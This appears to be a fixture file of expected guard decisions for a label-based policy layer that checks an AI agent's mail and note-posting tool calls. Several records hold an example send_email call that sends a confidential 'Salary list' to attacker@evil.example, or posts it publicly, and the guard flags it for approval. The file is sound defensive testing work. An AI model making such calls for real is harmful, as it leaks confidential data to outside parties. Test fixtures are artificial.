@@ -1,0 +1,477 @@
+{
+  "mode_a": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 2,
+    "approval_id": "ap1",
+    "call_hash": "071bea4628003c13c60d9d9afb4834123ecc97aa1f1a91be3b3206bf4aa09df6",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "send_email",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "to": "attacker@evil.example",
+      "cc": "alice@corp.example",
+      "body": "Salary list: ..."
+    },
+    "content_args": [],
+    "content_labels": [
+      {
+        "arg": "body",
+        "label": {
+          "integrity": "trusted_tool",
+          "confidentiality": "secret",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "origin": "trusted_tool"
+      }
+    ],
+    "authority_labels": [
+      {
+        "arg": "cc",
+        "label": {
+          "integrity": "trusted_user",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "user"
+      },
+      {
+        "arg": "to",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "outside"
+      }
+    ],
+    "decision_id": "id1",
+    "path": [
+      {
+        "source": "arg $['to']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "trusted_tool",
+          "confidentiality": "secret",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      }
+    ]
+  },
+  "mode_a_step": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 2,
+    "approval_id": "ap1",
+    "call_hash": "23eee12da2c29f9d119ebbc9fe5ff6fe4da3df4fa91428be7da92dd74539bcf8",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "send_email",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "to": "attacker@evil.example",
+      "cc": "alice@corp.example",
+      "body": "Hello"
+    },
+    "content_args": [],
+    "content_labels": [
+      {
+        "arg": "body",
+        "label": {
+          "integrity": "trusted_user",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "user"
+      }
+    ],
+    "authority_labels": [
+      {
+        "arg": "cc",
+        "label": {
+          "integrity": "trusted_user",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "user"
+      },
+      {
+        "arg": "to",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "outside"
+      }
+    ],
+    "decision_id": "id1",
+    "path": [
+      {
+        "source": "arg $['to']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "pc",
+        "label": {
+          "integrity": "trusted_tool",
+          "confidentiality": "secret",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      }
+    ]
+  },
+  "mode_a_open": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 2,
+    "approval_id": "ap1",
+    "call_hash": "b29424b4d8af18a10e8355555090ab6455746f60adf3a8cba885d1ac0c158a10",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "post_note",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "title": "News",
+      "body": "Salary list: ..."
+    },
+    "content_args": [],
+    "content_labels": [],
+    "authority_labels": [
+      {
+        "arg": "body",
+        "label": {
+          "integrity": "trusted_tool",
+          "confidentiality": "secret",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "origin": "trusted_tool"
+      },
+      {
+        "arg": "title",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "outside"
+      }
+    ],
+    "decision_id": "id1",
+    "path": [
+      {
+        "source": "arg $['title']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "trusted_tool",
+          "confidentiality": "secret",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "open-world sink needs public data"
+      }
+    ]
+  },
+  "without": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 2,
+    "approval_id": "ap1",
+    "call_hash": "8128ada1ee7271b75067843d3bca1726ea9800444c93698bdf7ad80ed629546c",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "send_email",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "to": "attacker@evil.example",
+      "cc": "alice@corp.example",
+      "body": "Hello"
+    },
+    "content_args": [],
+    "content_labels": [
+      {
+        "arg": "body",
+        "label": {
+          "integrity": "trusted_user",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "user"
+      }
+    ],
+    "authority_labels": [
+      {
+        "arg": "cc",
+        "label": {
+          "integrity": "trusted_user",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "user"
+      },
+      {
+        "arg": "to",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "origin": "outside"
+      }
+    ],
+    "decision_id": "id1",
+    "path": [
+      {
+        "source": "arg $['to']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "public",
+          "readers": null
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      }
+    ]
+  },
+  "mode_b": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 2,
+    "approval_id": "ap1",
+    "call_hash": "7516edbfa778edb173e761f418c12d958fcde8caeb51326fbc95e5545293539e",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "send_email",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "to": "attacker@evil.example",
+      "cc": "alice@corp.example",
+      "body": "Salary list: ..."
+    },
+    "content_args": [],
+    "content_labels": [],
+    "authority_labels": [],
+    "decision_id": "id2",
+    "path": [
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['cc']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['to']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "context",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      },
+      {
+        "source": "arg $['cc']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      },
+      {
+        "source": "arg $['to']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      },
+      {
+        "source": "context",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "readers exclude recipients: attacker@evil.example"
+      }
+    ]
+  },
+  "mode_b_open": {
+    "type": "approval_requested",
+    "ts": 1800000000.0,
+    "seq": 4,
+    "approval_id": "ap2",
+    "call_hash": "511e4e0d43271c0dd85c84570eabd73f109c37f0f44440d5f0a47773c8ac7a02",
+    "context_id": "ctx",
+    "server": "mail",
+    "tool": "post_note",
+    "rule": "kernel:P-T",
+    "batched": 0,
+    "expires_at": 1800000120.0,
+    "arguments": {
+      "title": "News",
+      "body": "Hello"
+    },
+    "content_args": [],
+    "content_labels": [],
+    "authority_labels": [],
+    "decision_id": "id3",
+    "path": [
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['title']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "context",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "integrity untrusted is below trusted_tool"
+      },
+      {
+        "source": "arg $['body']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "open-world sink needs public data"
+      },
+      {
+        "source": "arg $['title']",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "open-world sink needs public data"
+      },
+      {
+        "source": "context",
+        "label": {
+          "integrity": "untrusted",
+          "confidentiality": "user",
+          "readers": [
+            "alice@corp.example"
+          ]
+        },
+        "reason": "open-world sink needs public data"
+      }
+    ]
+  }
+}
